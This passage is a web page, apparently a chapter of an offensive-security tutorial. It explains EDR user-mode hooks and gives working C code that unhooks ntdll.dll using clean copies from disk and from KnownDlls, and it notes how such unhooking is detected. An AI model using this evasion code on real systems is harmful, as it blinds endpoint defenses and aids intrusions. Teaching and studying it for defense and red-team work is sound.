@@ -1,0 +1,606 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Unhooking Techniques · Malek Abbes</title>
+<meta name="description" content="Full and partial unhooking from disk, KnownDlls, suspended process, Perun&#x27;s Fart.">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' fill='%23d23c33'/%3E%3Ctext x='16' y='23' font-family='Georgia,serif' font-size='20' fill='%23f4f1e8' text-anchor='middle'%3ER%3C/text%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/style.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<div id="progress"></div>
+<header class="topbar">
+  <a class="brand" href="index.html">RING3 <span class="arrow">&#8594;</span> RING0</a>
+  <nav class="topnav">
+    <a href="index.html">Contents</a>
+    <a href="glossary.html">Glossary</a>
+    <a href="resources.html">Resources</a>
+    <a href="https://xmalekk.github.io/">Portfolio</a>
+    <a href="https://github.com/xMalekk/windows-internals">Source</a>
+  </nav>
+</header>
+<div class="layout">
+<aside class="rail-left"><div class="rail-head">Field Manual &middot; Contents</div><div class="rail-part">Begin Here</div><ul><li><a href="00-introduction.html"><span class="n">00</span><span>Introduction: The Descent</span></a></li></ul><div class="rail-part">Part I · Foundations</div><ul><li><a href="01-windows-architecture.html"><span class="n">01</span><span>Windows Architecture</span></a></li><li><a href="02-processes-threads-memory.html"><span class="n">02</span><span>Processes, Threads &amp; Memory</span></a></li><li><a href="03-pe-format.html"><span class="n">03</span><span>The PE Format</span></a></li><li><a href="04-dlls-and-loading.html"><span class="n">04</span><span>DLLs &amp; The Loader</span></a></li><li><a href="05-windows-apis-and-syscalls.html"><span class="n">05</span><span>Windows APIs &amp; The Syscall Path</span></a></li></ul><div class="rail-part">Part II · The Defensive Landscape</div><ul><li><a href="06-edr-architecture.html"><span class="n">06</span><span>EDR Architecture</span></a></li><li><a href="07-user-mode-hooks.html"><span class="n">07</span><span>User-Mode Hooking</span></a></li><li><a href="08-kernel-defenses.html"><span class="n">08</span><span>Kernel-Mode Defenses</span></a></li><li><a href="09-etw.html"><span class="n">09</span><span>ETW (Event Tracing for Windows)</span></a></li><li><a href="10-amsi.html"><span class="n">10</span><span>AMSI &amp; Script-Level Defenses</span></a></li></ul><div class="rail-part">Part III · Offensive Tradecraft</div><ul><li><a href="11-shellcode-and-loaders.html"><span class="n">11</span><span>Shellcode &amp; Loaders</span></a></li><li><a href="12-process-injection.html"><span class="n">12</span><span>Process Injection</span></a></li><li><a href="13-module-stomping.html"><span class="n">13</span><span>Module Stomping &amp; DLL Hollowing</span></a></li><li><a href="14-syscalls.html"><span class="n">14</span><span>Direct &amp; Indirect Syscalls</span></a></li><li><a href="15-unhooking.html" class="active"><span class="n">15</span><span>Unhooking Techniques</span></a></li><li><a href="16-call-stack-spoofing.html"><span class="n">16</span><span>Call Stack Spoofing</span></a></li><li><a href="17-sleep-obfuscation.html"><span class="n">17</span><span>Sleep Obfuscation</span></a></li><li><a href="18-amsi-etw-bypass.html"><span class="n">18</span><span>AMSI &amp; ETW Bypasses</span></a></li><li><a href="19-c2-frameworks.html"><span class="n">19</span><span>C2 Frameworks &amp; Infrastructure</span></a></li></ul><div class="rail-part">Part IV · Delivery &amp; Post-Exploitation</div><ul><li><a href="20-initial-access.html"><span class="n">20</span><span>Initial Access &amp; Delivery</span></a></li><li><a href="21-post-exploitation.html"><span class="n">21</span><span>Post-Exploitation Tradecraft</span></a></li></ul><div class="rail-part">Part V · Exploit Development</div><ul><li><a href="22-exploit-dev-foundations.html"><span class="n">22</span><span>Exploit Development Foundations</span></a></li></ul><div class="rail-part">Reference</div><ul><li><a href="glossary.html"><span class="n">§</span><span>Glossary</span></a></li><li><a href="resources.html"><span class="n">§</span><span>Resources</span></a></li></ul></aside>
+<main id="main" class="chapter">
+  <nav class="lessonbar"><a href="14-syscalls.html">&#8592; Direct &amp; Indirect Syscalls</a><a href="16-call-stack-spoofing.html">Call Stack Spoofing &#8594;</a></nav>
+  <span class="kicker">Part III · OFFENSIVE TRADECRAFT · Chapter 15 &middot; 13 min read</span>
+  <h1>Unhooking Techniques</h1>
+  <article class="prose">
+<p>EDR hooks live inside your process's copy of ntdll.dll. Because ntdll is mapped into your own address space, you have full read/write access to it. Unhooking means replacing the EDR-modified bytes with the original, clean bytes - restoring every hooked function to its unpatched state so API calls go straight to the kernel without passing through the EDR handler.</p>
+<h2 id="why-unhooking-works">Why Unhooking Works</h2>
+<p>When the EDR injects its DLL into your process, it overwrites the first bytes of key ntdll functions with <code>JMP</code> instructions pointing to the EDR's analysis code. The original bytes (the <code>mov r10, rcx; mov eax, SSN</code> syscall stub) still exist in two places:</p>
+<ol>
+<li><strong>On disk</strong> - <code>C:\Windows\System32\ntdll.dll</code> is the unmodified file</li>
+<li><strong>In the KnownDlls section</strong> - <code>\KnownDlls\ntdll.dll</code> is a cached, clean kernel section object</li>
+<li><strong>In other processes</strong> - a freshly created suspended process hasn't been hooked yet (there's a timing window)</li>
+</ol>
+<p>The strategy: read clean bytes from one of these sources, overwrite the hooked in-memory copy, and hooks disappear.</p>
+<h2 id="full-unhooking-from-disk">Full Unhooking from Disk</h2>
+<p>Read the clean ntdll.dll file from <code>C:\Windows\System32\</code>, find its <code>.text</code> section, and overwrite the hooked <code>.text</code> section in memory.</p>
+<div class="highlight"><pre><span></span><code><span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;windows.h&gt;</span>
+<span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;stdio.h&gt;</span>
+
+<span class="n">BOOL</span><span class="w"> </span><span class="nf">UnhookNtdllFromDisk</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="c1">// 1. Open the clean ntdll from disk</span>
+<span class="w">    </span><span class="n">HANDLE</span><span class="w"> </span><span class="n">hFile</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CreateFileA</span><span class="p">(</span>
+<span class="w">        </span><span class="s">"C:</span><span class="se">\\</span><span class="s">Windows</span><span class="se">\\</span><span class="s">System32</span><span class="se">\\</span><span class="s">ntdll.dll"</span><span class="p">,</span>
+<span class="w">        </span><span class="n">GENERIC_READ</span><span class="p">,</span>
+<span class="w">        </span><span class="n">FILE_SHARE_READ</span><span class="p">,</span>
+<span class="w">        </span><span class="nb">NULL</span><span class="p">,</span>
+<span class="w">        </span><span class="n">OPEN_EXISTING</span><span class="p">,</span>
+<span class="w">        </span><span class="mi">0</span><span class="p">,</span>
+<span class="w">        </span><span class="nb">NULL</span>
+<span class="w">    </span><span class="p">);</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">hFile</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">INVALID_HANDLE_VALUE</span><span class="p">)</span><span class="w"> </span><span class="k">return</span><span class="w"> </span><span class="n">FALSE</span><span class="p">;</span>
+
+<span class="w">    </span><span class="c1">// 2. Create a file mapping (section object)</span>
+<span class="w">    </span><span class="n">HANDLE</span><span class="w"> </span><span class="n">hMapping</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CreateFileMapping</span><span class="p">(</span><span class="n">hFile</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_READONLY</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="o">!</span><span class="n">hMapping</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="n">CloseHandle</span><span class="p">(</span><span class="n">hFile</span><span class="p">);</span><span class="w"> </span><span class="k">return</span><span class="w"> </span><span class="n">FALSE</span><span class="p">;</span><span class="w"> </span><span class="p">}</span>
+
+<span class="w">    </span><span class="c1">// 3. Map the clean ntdll into our process (read-only)</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">cleanNtdll</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">MapViewOfFile</span><span class="p">(</span><span class="n">hMapping</span><span class="p">,</span><span class="w"> </span><span class="n">FILE_MAP_READ</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="o">!</span><span class="n">cleanNtdll</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="n">CloseHandle</span><span class="p">(</span><span class="n">hMapping</span><span class="p">);</span><span class="w"> </span><span class="n">CloseHandle</span><span class="p">(</span><span class="n">hFile</span><span class="p">);</span><span class="w"> </span><span class="k">return</span><span class="w"> </span><span class="n">FALSE</span><span class="p">;</span><span class="w"> </span><span class="p">}</span>
+
+<span class="w">    </span><span class="c1">// 4. Get the hooked ntdll base address (currently loaded in our process)</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">hookedNtdll</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">GetModuleHandleA</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// 5. Parse the PE headers of the clean copy to find .text section</span>
+<span class="w">    </span><span class="n">PIMAGE_DOS_HEADER</span><span class="w"> </span><span class="n">dosHeader</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">PIMAGE_DOS_HEADER</span><span class="p">)</span><span class="n">cleanNtdll</span><span class="p">;</span>
+<span class="w">    </span><span class="n">PIMAGE_NT_HEADERS</span><span class="w"> </span><span class="n">ntHeaders</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">PIMAGE_NT_HEADERS</span><span class="p">)(</span><span class="n">cleanNtdll</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">dosHeader</span><span class="o">-&gt;</span><span class="n">e_lfanew</span><span class="p">);</span>
+<span class="w">    </span><span class="n">PIMAGE_SECTION_HEADER</span><span class="w"> </span><span class="n">section</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">IMAGE_FIRST_SECTION</span><span class="p">(</span><span class="n">ntHeaders</span><span class="p">);</span>
+
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="n">WORD</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">ntHeaders</span><span class="o">-&gt;</span><span class="n">FileHeader</span><span class="p">.</span><span class="n">NumberOfSections</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">memcmp</span><span class="p">(</span><span class="n">section</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">Name</span><span class="p">,</span><span class="w"> </span><span class="s">".text"</span><span class="p">,</span><span class="w"> </span><span class="mi">5</span><span class="p">)</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="c1">// 6. Found .text - get its location in both copies</span>
+<span class="w">            </span><span class="c1">//    In the CLEAN copy (file mapping): use PointerToRawData (file offset)</span>
+<span class="w">            </span><span class="c1">//    In the HOOKED copy (loaded in memory): use VirtualAddress (RVA)</span>
+<span class="w">            </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">cleanText</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">cleanNtdll</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">section</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">PointerToRawData</span><span class="p">;</span>
+<span class="w">            </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">hookedText</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">hookedNtdll</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">section</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">VirtualAddress</span><span class="p">;</span>
+<span class="w">            </span><span class="n">DWORD</span><span class="w"> </span><span class="n">textSize</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">section</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">Misc</span><span class="p">.</span><span class="n">VirtualSize</span><span class="p">;</span>
+
+<span class="w">            </span><span class="c1">// 7. Make the hooked .text writable</span>
+<span class="w">            </span><span class="n">DWORD</span><span class="w"> </span><span class="n">oldProtect</span><span class="p">;</span>
+<span class="w">            </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">hookedText</span><span class="p">,</span><span class="w"> </span><span class="n">textSize</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">oldProtect</span><span class="p">);</span>
+
+<span class="w">            </span><span class="c1">// 8. Overwrite hooked bytes with clean bytes</span>
+<span class="w">            </span><span class="n">memcpy</span><span class="p">(</span><span class="n">hookedText</span><span class="p">,</span><span class="w"> </span><span class="n">cleanText</span><span class="p">,</span><span class="w"> </span><span class="n">textSize</span><span class="p">);</span>
+
+<span class="w">            </span><span class="c1">// 9. Restore original protection</span>
+<span class="w">            </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">hookedText</span><span class="p">,</span><span class="w"> </span><span class="n">textSize</span><span class="p">,</span><span class="w"> </span><span class="n">oldProtect</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">oldProtect</span><span class="p">);</span>
+
+<span class="w">            </span><span class="k">break</span><span class="p">;</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="c1">// Cleanup</span>
+<span class="w">    </span><span class="n">UnmapViewOfFile</span><span class="p">(</span><span class="n">cleanNtdll</span><span class="p">);</span>
+<span class="w">    </span><span class="n">CloseHandle</span><span class="p">(</span><span class="n">hMapping</span><span class="p">);</span>
+<span class="w">    </span><span class="n">CloseHandle</span><span class="p">(</span><span class="n">hFile</span><span class="p">);</span>
+
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">TRUE</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<h3 id="what-happens-step-by-step">What happens step by step</h3>
+<table>
+<thead>
+<tr>
+<th>Step</th>
+<th>What happens</th>
+<th>Why</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Open file</td>
+<td><code>CreateFileA("ntdll.dll")</code></td>
+<td>Gets a handle to the clean file on disk</td>
+</tr>
+<tr>
+<td>Map file</td>
+<td><code>CreateFileMapping</code> + <code>MapViewOfFile</code></td>
+<td>Maps file contents into memory without going through the loader</td>
+</tr>
+<tr>
+<td>Find .text</td>
+<td>Parse PE section table</td>
+<td><code>.text</code> contains all the code - including the hooked syscall stubs</td>
+</tr>
+<tr>
+<td>Make writable</td>
+<td><code>VirtualProtect(PAGE_EXECUTE_READWRITE)</code></td>
+<td>The .text section is normally read+execute only; we need write access</td>
+</tr>
+<tr>
+<td>Copy</td>
+<td><code>memcpy(hooked, clean, size)</code></td>
+<td>Every hooked JMP instruction is overwritten with the original syscall stub</td>
+</tr>
+<tr>
+<td>Restore</td>
+<td><code>VirtualProtect(original)</code></td>
+<td>Put permissions back to avoid leaving RWX pages (detection signal)</td>
+</tr>
+</tbody>
+</table>
+<h3 id="file-offset-vs-rva">File offset vs RVA</h3>
+<p>A critical detail: the clean copy is a raw file mapping, so section data is at <code>PointerToRawData</code> (file offset). The loaded/hooked copy has sections at <code>VirtualAddress</code> (RVA from the image base). These values differ because file alignment (typically 0x200) differs from memory alignment (typically 0x1000). Using the wrong offset gives you garbage.</p>
+<h3 id="limitations">Limitations</h3>
+<ul>
+<li><strong>File I/O is monitored</strong>: <code>CreateFile</code> on ntdll.dll triggers the minifilter. Some EDRs flag this as suspicious.</li>
+<li><strong>VirtualProtect on .text is monitored</strong>: Changing ntdll's code section to writable triggers EDR detection.</li>
+<li><strong>Integrity checks</strong>: Some EDRs periodically verify that their hooks are intact. After unhooking, the next integrity check detects the tampering.</li>
+</ul>
+<h2 id="unhooking-from-knowndlls">Unhooking from KnownDlls</h2>
+<p><code>\KnownDlls\ntdll.dll</code> is a section object cached by the kernel. Using it avoids file I/O entirely - no <code>CreateFile</code>, no minifilter event.</p>
+<div class="highlight"><pre><span></span><code><span class="n">BOOL</span><span class="w"> </span><span class="nf">UnhookNtdllFromKnownDlls</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="c1">// 1. Open the KnownDlls section for ntdll</span>
+<span class="w">    </span><span class="n">HANDLE</span><span class="w"> </span><span class="n">hSection</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">NULL</span><span class="p">;</span>
+<span class="w">    </span><span class="n">UNICODE_STRING</span><span class="w"> </span><span class="n">name</span><span class="p">;</span>
+<span class="w">    </span><span class="n">OBJECT_ATTRIBUTES</span><span class="w"> </span><span class="n">oa</span><span class="p">;</span>
+
+<span class="w">    </span><span class="c1">// We need to use ntdll functions to open KnownDlls</span>
+<span class="w">    </span><span class="c1">// But ntdll is hooked... however, these specific functions</span>
+<span class="w">    </span><span class="c1">// (RtlInitUnicodeString, NtOpenSection, NtMapViewOfSection)</span>
+<span class="w">    </span><span class="c1">// are usually NOT hooked because they're not security-relevant</span>
+<span class="w">    </span><span class="k">typedef</span><span class="w"> </span><span class="n">VOID</span><span class="w"> </span><span class="p">(</span><span class="n">NTAPI</span><span class="w"> </span><span class="o">*</span><span class="n">pRtlInitUnicodeString</span><span class="p">)(</span><span class="n">PUNICODE_STRING</span><span class="p">,</span><span class="w"> </span><span class="n">PCWSTR</span><span class="p">);</span>
+<span class="w">    </span><span class="k">typedef</span><span class="w"> </span><span class="n">NTSTATUS</span><span class="w"> </span><span class="p">(</span><span class="n">NTAPI</span><span class="w"> </span><span class="o">*</span><span class="n">pNtOpenSection</span><span class="p">)(</span><span class="n">PHANDLE</span><span class="p">,</span><span class="w"> </span><span class="n">ACCESS_MASK</span><span class="p">,</span><span class="w"> </span><span class="n">POBJECT_ATTRIBUTES</span><span class="p">);</span>
+<span class="w">    </span><span class="k">typedef</span><span class="w"> </span><span class="n">NTSTATUS</span><span class="w"> </span><span class="p">(</span><span class="n">NTAPI</span><span class="w"> </span><span class="o">*</span><span class="n">pNtMapViewOfSection</span><span class="p">)(</span><span class="n">HANDLE</span><span class="p">,</span><span class="w"> </span><span class="n">HANDLE</span><span class="p">,</span><span class="w"> </span><span class="n">PVOID</span><span class="o">*</span><span class="p">,</span><span class="w"> </span><span class="n">ULONG_PTR</span><span class="p">,</span><span class="w"> </span><span class="n">SIZE_T</span><span class="p">,</span><span class="w"> </span><span class="n">PLARGE_INTEGER</span><span class="p">,</span><span class="w"> </span><span class="n">PSIZE_T</span><span class="p">,</span><span class="w"> </span><span class="n">DWORD</span><span class="p">,</span><span class="w"> </span><span class="n">ULONG</span><span class="p">,</span><span class="w"> </span><span class="n">ULONG</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">HMODULE</span><span class="w"> </span><span class="n">ntdll</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetModuleHandleA</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">);</span>
+<span class="w">    </span><span class="n">pRtlInitUnicodeString</span><span class="w"> </span><span class="n">fRtlInit</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">pRtlInitUnicodeString</span><span class="p">)</span><span class="n">GetProcAddress</span><span class="p">(</span><span class="n">ntdll</span><span class="p">,</span><span class="w"> </span><span class="s">"RtlInitUnicodeString"</span><span class="p">);</span>
+<span class="w">    </span><span class="n">pNtOpenSection</span><span class="w"> </span><span class="n">fNtOpenSection</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">pNtOpenSection</span><span class="p">)</span><span class="n">GetProcAddress</span><span class="p">(</span><span class="n">ntdll</span><span class="p">,</span><span class="w"> </span><span class="s">"NtOpenSection"</span><span class="p">);</span>
+<span class="w">    </span><span class="n">pNtMapViewOfSection</span><span class="w"> </span><span class="n">fNtMapView</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">pNtMapViewOfSection</span><span class="p">)</span><span class="n">GetProcAddress</span><span class="p">(</span><span class="n">ntdll</span><span class="p">,</span><span class="w"> </span><span class="s">"NtMapViewOfSection"</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">fRtlInit</span><span class="p">(</span><span class="o">&amp;</span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="sa">L</span><span class="s">"</span><span class="se">\\</span><span class="s">KnownDlls</span><span class="se">\\</span><span class="s">ntdll.dll"</span><span class="p">);</span>
+<span class="w">    </span><span class="n">InitializeObjectAttributes</span><span class="p">(</span><span class="o">&amp;</span><span class="n">oa</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="n">OBJ_CASE_INSENSITIVE</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// 2. Open the section</span>
+<span class="w">    </span><span class="n">NTSTATUS</span><span class="w"> </span><span class="n">status</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">fNtOpenSection</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hSection</span><span class="p">,</span><span class="w"> </span><span class="n">SECTION_MAP_READ</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">oa</span><span class="p">);</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">status</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="k">return</span><span class="w"> </span><span class="n">FALSE</span><span class="p">;</span>
+
+<span class="w">    </span><span class="c1">// 3. Map it into our process</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">cleanNtdll</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">NULL</span><span class="p">;</span>
+<span class="w">    </span><span class="n">SIZE_T</span><span class="w"> </span><span class="n">viewSize</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="w">    </span><span class="n">status</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">fNtMapView</span><span class="p">(</span><span class="n">hSection</span><span class="p">,</span><span class="w"> </span><span class="n">GetCurrentProcess</span><span class="p">(),</span><span class="w"> </span><span class="p">(</span><span class="n">PVOID</span><span class="o">*</span><span class="p">)</span><span class="o">&amp;</span><span class="n">cleanNtdll</span><span class="p">,</span>
+<span class="w">                        </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">viewSize</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="w"> </span><span class="cm">/*ViewUnmap*/</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_READONLY</span><span class="p">);</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">status</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="n">CloseHandle</span><span class="p">(</span><span class="n">hSection</span><span class="p">);</span><span class="w"> </span><span class="k">return</span><span class="w"> </span><span class="n">FALSE</span><span class="p">;</span><span class="w"> </span><span class="p">}</span>
+
+<span class="w">    </span><span class="c1">// 4. Now cleanNtdll is a properly loaded image (not a raw file)</span>
+<span class="w">    </span><span class="c1">//    So we use VirtualAddress (not PointerToRawData)</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">hookedNtdll</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">ntdll</span><span class="p">;</span>
+
+<span class="w">    </span><span class="n">PIMAGE_DOS_HEADER</span><span class="w"> </span><span class="n">dos</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">PIMAGE_DOS_HEADER</span><span class="p">)</span><span class="n">cleanNtdll</span><span class="p">;</span>
+<span class="w">    </span><span class="n">PIMAGE_NT_HEADERS</span><span class="w"> </span><span class="n">nt</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">PIMAGE_NT_HEADERS</span><span class="p">)(</span><span class="n">cleanNtdll</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">dos</span><span class="o">-&gt;</span><span class="n">e_lfanew</span><span class="p">);</span>
+<span class="w">    </span><span class="n">PIMAGE_SECTION_HEADER</span><span class="w"> </span><span class="n">sec</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">IMAGE_FIRST_SECTION</span><span class="p">(</span><span class="n">nt</span><span class="p">);</span>
+
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="n">WORD</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">nt</span><span class="o">-&gt;</span><span class="n">FileHeader</span><span class="p">.</span><span class="n">NumberOfSections</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">memcmp</span><span class="p">(</span><span class="n">sec</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">Name</span><span class="p">,</span><span class="w"> </span><span class="s">".text"</span><span class="p">,</span><span class="w"> </span><span class="mi">5</span><span class="p">)</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="c1">// Both are mapped images, so both use VirtualAddress</span>
+<span class="w">            </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">cleanText</span><span class="w">  </span><span class="o">=</span><span class="w"> </span><span class="n">cleanNtdll</span><span class="w">  </span><span class="o">+</span><span class="w"> </span><span class="n">sec</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">VirtualAddress</span><span class="p">;</span>
+<span class="w">            </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">hookedText</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">hookedNtdll</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">sec</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">VirtualAddress</span><span class="p">;</span>
+<span class="w">            </span><span class="n">DWORD</span><span class="w"> </span><span class="n">textSize</span><span class="w">   </span><span class="o">=</span><span class="w"> </span><span class="n">sec</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">Misc</span><span class="p">.</span><span class="n">VirtualSize</span><span class="p">;</span>
+
+<span class="w">            </span><span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="w">            </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">hookedText</span><span class="p">,</span><span class="w"> </span><span class="n">textSize</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+<span class="w">            </span><span class="n">memcpy</span><span class="p">(</span><span class="n">hookedText</span><span class="p">,</span><span class="w"> </span><span class="n">cleanText</span><span class="p">,</span><span class="w"> </span><span class="n">textSize</span><span class="p">);</span>
+<span class="w">            </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">hookedText</span><span class="p">,</span><span class="w"> </span><span class="n">textSize</span><span class="p">,</span><span class="w"> </span><span class="n">old</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+<span class="w">            </span><span class="k">break</span><span class="p">;</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="c1">// Unmap clean copy</span>
